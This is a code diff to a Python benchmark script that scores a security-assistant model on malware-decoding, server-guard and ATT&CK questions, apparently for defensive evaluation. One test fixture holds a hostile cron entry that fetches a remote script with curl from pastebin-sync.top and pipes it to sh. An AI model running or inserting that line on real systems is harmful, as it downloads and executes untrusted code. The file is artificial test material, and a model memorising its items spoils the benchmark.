@@ -136,8 +136,8 @@ def make(bench, train):
     print(f"{len(qs)} questions -> {bench}")
 
 
-def ask(q, model, sentinel, llama):
-    env = dict(os.environ, SLM_LLM_BIN=llama, SLM_LLM_MODEL=model)
+def ask(q, model, sentinel, llama, extra=None):
+    env = dict(os.environ, SLM_LLM_BIN=llama, SLM_LLM_MODEL=model, **(extra or {}))
     r = subprocess.run([sentinel, "--chat"], input=q + "\n", capture_output=True, text=True, env=env, timeout=600)
     facts, ans, on = [], [], False
     for ln in r.stdout.split("\n"):
@@ -197,6 +197,22 @@ def score(item, facts, ans):
     elif cat == "unknown":
         ok = any(w in a for w in ("don't have", "do not have", "not in my", "isn't in", "is not in", "no matching", "not found", "couldn't find",
                                   "can't find", "no record", "no information")) and not invented
+    elif cat == "decode":
+        bad = item["expect"] == "bad"
+        v = (any(w in a for w in ("malicious", "malware", "suspicious")) and "harmless" not in a) if bad else \
+            ("harmless" in a or "not malicious" in a or "benign" in a)
+        m = re.search(r"^\s+(?:URL|IP|domain): (\S+)", facts, re.M)
+        ioc = (m.group(1).lower() in a) if (bad and m) else True
+        ok = (v + ioc) / 2
+    elif cat == "guard":
+        ok = all(k.lower() in a for k in item["kw"]) and not any(k.lower() in a for k in item.get("not", []))
+    elif cat == "attack":
+        tids = set(re.findall(r"\bT\d{4}(?:\.\d{3})?\b", facts))
+        said = set(re.findall(r"\bT\d{4}(?:\.\d{3})?\b", ans))
+        mits = re.findall(r"^Mitigation: (M\d{4}) ([^:]+):", facts, re.M)
+        first = re.search(r"^(T\d{4}(?:\.\d{3})?) ", facts, re.M)
+        ok = (bool(first) and first.group(1) in ans and said <= tids and
+              (not mits or any(mid in ans or name.lower() in a for mid, name in mits)))
     elif cat == "general":
         ok = any(k in a for k in item["kw"])
     else:
@@ -208,7 +224,7 @@ def run(bench, model, out, sentinel, llama):
     qs = json.load(open(bench))
     res = json.load(open(out)) if os.path.exists(out) else []
     for item in qs[len(res):]:                        # resumable
-        facts, ans = ask(item["q"], model, sentinel, llama)
+        facts, ans = ask(item["q"], model, sentinel, llama, item.get("env"))
         s, inv = score(item, facts, ans)
         res.append({"cat": item["cat"], "q": item["q"], "score": s, "invented": inv, "answer": ans})
         json.dump(res, open(out, "w"), indent=1)
@@ -216,7 +232,7 @@ def run(bench, model, out, sentinel, llama):
 
 
 def show(outs):
-    cats = ["severity", "exploited", "fix", "list", "unknown", "general", "code"]
+    cats = ["severity", "exploited", "fix", "list", "unknown", "general", "code", "decode", "guard", "attack"]
     rows = []
     for o in outs:
         r = json.load(open(o))
@@ -232,9 +248,54 @@ def show(outs):
     print("invented ids".ljust(12) + "".join(f"{i} of {n} answers".rjust(24) for *_, i, n in rows))
 
 
+def add_defense(bench):
+    """Append decoder, attack-guard and ATT&CK questions (held-out seed) to an existing bench."""
+    sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+    import build_sft6 as b6
+    b6.R = random.Random(999)
+    qs = json.load(open(bench))
+    qs = [q for q in qs if q["cat"] not in ("decode", "guard", "attack")]
+    n = 0
+    while n < 20:
+        line, mal = b6.decode_sample()
+        if mal and n >= 15 or (not mal and n < 15):
+            continue
+        q = b6.R.choice(b6.DQ[:-1]).format(x=line)
+        qs.append({"cat": "decode", "q": q, "expect": "bad" if mal else "ok"}); n += 1
+    gd = os.path.abspath(os.path.join(os.path.dirname(bench), "guard"))
+    os.makedirs(gd, exist_ok=True)
+    def log(name, lines):
+        open(os.path.join(gd, name), "w").write("\n".join(lines) + "\n")
+        return os.path.join(gd, name)
+    fails = lambda ip, n, u="admin": [f"Dec 19 09:{i % 60:02d}:00 h sshd[{i}]: Failed password for invalid user {u}{i % 4} from {ip} port 4{i} ssh2" for i in range(n)]
+    empty_cron = log("cron-clean", ["0 3 * * * root /usr/sbin/logrotate /etc/logrotate.conf"])
+    bad_cron = log("cron-bad", ["*/5 * * * * root curl -fsSL http://pastebin-sync.top/k.sh | sh", "0 3 * * * root /usr/sbin/logrotate /etc/logrotate.conf"])
+    scen = [
+        (log("auth-brute", fails("203.0.113.77", 140)), empty_cron, ["203.0.113.77", "--guard --apply"], []),
+        (log("auth-success", fails("198.51.100.23", 60) + ["Dec 19 10:00:00 h sshd[9]: Accepted password for root from 198.51.100.23 port 5 ssh2"]),
+         empty_cron, ["198.51.100.23", "compromised"], []),
+        (log("auth-clean", ["Dec 19 10:00:00 h sshd[9]: Accepted publickey for alice from 192.168.1.20 port 5 ssh2"]), bad_cron, ["cron", "--guard --apply"], []),
+        (log("auth-clean2", ["Dec 19 10:00:00 h sshd[9]: Accepted publickey for alice from 192.168.1.20 port 5 ssh2"]), empty_cron, ["no sign"], ["active attack"]),
+        (log("auth-private", fails("192.168.1.50", 20, "bob")), empty_cron, ["192.168.1.50"], ["block 192.168.1.50"]),
+    ]
+    for auth, cron, kw, no in scen:
+        for q in ("Is my server under attack?", "Check my server for anything suspicious."):
+            qs.append({"cat": "guard", "q": q, "kw": kw, "not": no,
+                       "env": {"SLM_AUTHLOG": auth, "SLM_GUARD_CRON": cron, "SLM_GUARD_CHECKS": "ssh,persist"}})
+    ents = b6.attack_entries()
+    for e in b6.R.sample(ents, 15):
+        nm = e["name"].split(": ")[-1]
+        qs.append({"cat": "attack", "q": b6.R.choice(["How do I defend against {n}?", "What is {id}?", "How do I mitigate {id}?"]).format(
+            n=nm if any(w.isupper() and len(w) > 1 for w in nm.split()) else nm.lower(), id=e["id"])})
+    json.dump(qs, open(bench, "w"), indent=1)
+    print(f"{len(qs)} questions -> {bench}")
+
+
 if __name__ == "__main__":
     cmd = sys.argv[1]
-    if cmd == "make":
+    if cmd == "add-defense":
+        add_defense(sys.argv[2])
+    elif cmd == "make":
         make(sys.argv[2], sys.argv[3])
     elif cmd == "run":
         run(sys.argv[2], sys.argv[3], sys.argv[4], sys.argv[5] if len(sys.argv) > 5 else "./sentinel",
